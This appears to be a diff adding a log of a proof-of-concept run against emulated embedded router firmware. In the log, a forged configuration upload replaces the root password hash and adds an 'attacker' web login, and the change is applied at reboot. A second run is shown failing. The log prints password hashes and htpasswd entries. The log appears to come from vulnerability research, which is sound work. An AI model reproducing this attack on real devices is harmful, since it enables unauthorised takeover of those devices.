@@ -1,0 +1,149 @@
+=== GUEST BEFORE ===
+19.43 11.90
+--- /etc_flash/shadow
+root:$1$gUZPHTUD$DbaZKKjKaxAXLAhQBD5Fq0::0:::::
+user:$1$RZezJ5Zs$Cz7St/2HAbVGzSlFZxNHV/::0:::::
+--- /var/web/.htpasswd
+insys:0NEbnaRFi3BNw
+--- /etc_flash/htpasswd_changed
+ls: /etc_flash/htpasswd_changed: No such file or directory
+--- /etc_flash/PWNED_BY_CVE_POC
+ls: /etc_flash/PWNED_BY_CVE_POC: No such file or directory
+=
+=== GUEST STAGED (cgi_c_update 'c' branch replayed by hand on the forged upload) ===
+*** WARNING : deprecated key derivation used.
+Using -iter or -pbkdf2 would be better.
+total 24
+drwxr-xr-x    2 root     root            80 Dec 28 22:58 .
+drwxr-xr-x    3 root     root           240 Dec 28 22:58 ..
+-rw-r--r--    1 root     root         17978 Dec 28 22:58 image
+-rw-r--r--    1 root     root            52 Dec 28 22:58 image.md5
+=
+=== GUEST AFTER ===
+46.88 37.06
+--- /etc_flash/PWNED_BY_CVE_POC
+forged config.bin accepted by cgi_c_write_image
+--- /etc_flash/shadow
+root:$1$3T4u1cnv$IIlOAA/VFY5efH9hZc.er.::0:::::
+user:$1$RZezJ5Zs$Cz7St/2HAbVGzSlFZxNHV/::0:::::
+--- /etc_flash/htpasswd_changed
+attacker:kZJVnhpuTLlls
+--- /etc_flash/config_magic
+2000
+0018
+update
+--- /tmp/update
+total 4
+drwxr-xr-x    2 root     root            60 Dec 28 22:58 .
+drwxr-xr-x    3 root     root           260 Dec 28 22:58 ..
+-rw-r--r--    1 root     root            52 Dec 28 22:58 image.md5
+--- /tmp/update/image.md5
+c8bb155dad3c3e5a0e9a99b979dfa9e6  /tmp/update/image
+=
+=== GUEST APPLY (startup_moros lines 62 and 65-66: cp -a /etc_flash/* /etc/ ; htpasswd_changed -> /var/web/.htpasswd) ===
+cp: can't create '/etc/ppp/ip-pre-up': File exists
+cp: can't create '/etc/ppp/ip-down': File exists
+cp: can't create '/etc/ppp/ip-up': File exists
+--- /etc/shadow
+root:$1$3T4u1cnv$IIlOAA/VFY5efH9hZc.er.::0:::::
+user:$1$RZezJ5Zs$Cz7St/2HAbVGzSlFZxNHV/::0:::::
+--- /var/web/.htpasswd
+attacker:kZJVnhpuTLlls
+=
+=== GUEST REBOOT ===
+[ ] Initializing inetd mode configuration
+[.] stunnel 5.67 on arm-unknown-linux-gnu platform
+[.] Compiled/running with OpenSSL 1.1.1q  5 Jul 2022
+[.] Threading:FORK Sockets:POLL,IPv6 TLS:OCSP,PSK,SNI
+[ ] errno: (*__errno_location ())
+[ ] Initializing inetd mode configuration
+[.] Reading configuration from file /etc/stunnel.conf
+[.] UTF-8 byte order mark not detected
+[ ] Compression disabled
+[ ] No PRNG seeding was required
+[ ] Initializing service [https]
+[ ] User-specified security level set: 1
+[ ] Ciphers: HIGH:!aNULL:!SSLv2:!DH:!kDHEPSK
+[ ] TLSv1.3 ciphersuites: TLS_AES_256_GCM_SHA384:TLS_AES_128_GCM_SHA256:TLS_CHACHA20_POLY1305_SHA256
+[ ] TLS options: 0x2100004 (+0x0, -0xBECCEDEC00000000)
+[ ] Session resumption enabled
+[ ] Loading certificate from file: /usr/bin/https
+[!] error queue: NA:0: error:140DC009:lib(20):func(220):reason(9)
+[!] SSL_CTX_use_certificate_chain_file: NA:0: error:0909006C:lib(9):func(144):reason(108)
+[!] Service [https]: Failed to initialize TLS context
+[!] Configuration failed
+[ ] Deallocating temporary section defaults
+[ ] Deallocating section [https]
+killall: /usr/bin/io_handler: no process killed
+killall: io_handler: no process killed
+[   65.760029] 8<--- cut here ---
+[   65.760350] io_handler: unhandled page fault (11) at 0x00000000, code 0x005
+[   65.760616] [00000000] *pgd=00000000
+[   65.760813] CPU: 0 PID: 704 Comm: io_handler Not tainted 6.1.149 #3
+[   65.761124] Hardware name: Generic DT based system
+[   65.761314] PC is at 0x401e27ec
+[   65.761457] LR is at 0x4b91fc
+[   65.761572] pc : [<401e27ec>]    lr : [<004b91fc>]    psr: 20000010
+[   65.761847] sp : bef56d3c  ip : 005a1cf4  fp : 00000000
+[   65.762083] r10: 4029d000  r9 : 00000001  r8 : 005a50d8
+[   65.762285] r7 : 00000028  r6 : 005a50d8  r5 : 00000190  r4 : 00000000
+[   65.762517] r3 : 00000904  r2 : 00000000  r1 : 00000190  r0 : 005a50d8
+[   65.762754] Flags: nzCv  IRQs on  FIQs on  Mode USER_32  ISA ARM  Segment user
+[   65.763029] Control: 10c5387d  Table: 48c74059  DAC: 00000055
+[   66.117413] 
+=== GUEST BEFORE ===
+19.88 12.26
+--- /etc_flash/shadow
+root:$1$gUZPHTUD$DbaZKKjKaxAXLAhQBD5Fq0::0:::::
+user:$1$RZezJ5Zs$Cz7St/2HAbVGzSlFZxNHV/::0:::::
+--- /var/web/.htpasswd
+insys:0NEbnaRFi3BNw
+--- /etc_flash/htpasswd_changed
+ls: /etc_flash/htpasswd_changed: No such file or directory
+--- /etc_flash/PWNED_BY_CVE_POC
+ls: /etc_flash/PWNED_BY_CVE_POC: No such file or directory
+=
+=== GUEST STAGED (cgi_c_update 'c' branch replayed by hand on the forged upload) ===
+*** WARNING : deprecated key derivation used.
+Using -iter or -pbkdf2 would be better.
+total 24
+drwxr-xr-x    2 root     root            80 Dec 28 22:59 .
+drwxr-xr-x    3 root     root           200 Dec 28 22:59 ..
+-rw-r--r--    1 root     root         17978 Dec 28 22:59 image
+-rw-r--r--    1 root     root            52 Dec 28 22:59 image.md5
+=
+=== GUEST AFTER ===
+105.86 97.19
+--- /etc_flash/PWNED_BY_CVE_POC
+cat: can't open '/etc_flash/PWNED_BY_CVE_POC': No such file or directory
+--- /etc_flash/shadow
+root:$1$gUZPHTUD$DbaZKKjKaxAXLAhQBD5Fq0::0:::::
+user:$1$RZezJ5Zs$Cz7St/2HAbVGzSlFZxNHV/::0:::::
+--- /etc_flash/htpasswd_changed
+cat: can't open '/etc_flash/htpasswd_changed': No such file or directory
+--- /etc_flash/config_magic
+2000
+0018
+default-configuration
+--- /tmp/update
+total 24
+drwxr-xr-x    2 root     root            80 Dec 28 22:59 .
+drwxr-xr-x    3 root     root           200 Dec 28 23:00 ..
+-rw-r--r--    1 root     root         17978 Dec 28 22:59 image
+-rw-r--r--    1 root     root            52 Dec 28 22:59 image.md5
+--- /tmp/update/image.md5
+c8bb155dad3c3e5a0e9a99b979dfa9e6  /tmp/update/image
+=
+=== GUEST APPLY (startup_moros lines 62 and 65-66: cp -a /etc_flash/* /etc/ ; htpasswd_changed -> /var/web/.htpasswd) ===
+cp: can't create '/etc/localtime': File exists
+cp: can't create '/etc/ppp/ip-pre-up': File exists
+cp: can't create '/etc/ppp/ip-down': File exists
+cp: can't create '/etc/ppp/ip-up': File exists
+--- /etc/shadow
+root:$1$gUZPHTUD$DbaZKKjKaxAXLAhQBD5Fq0::0:::::
+user:$1$RZezJ5Zs$Cz7St/2HAbVGzSlFZxNHV/::0:::::
+--- /var/web/.htpasswd
+insys:0NEbnaRFi3BNw
+=
+=== GUEST REBOOT ===
+[  125.106643] 
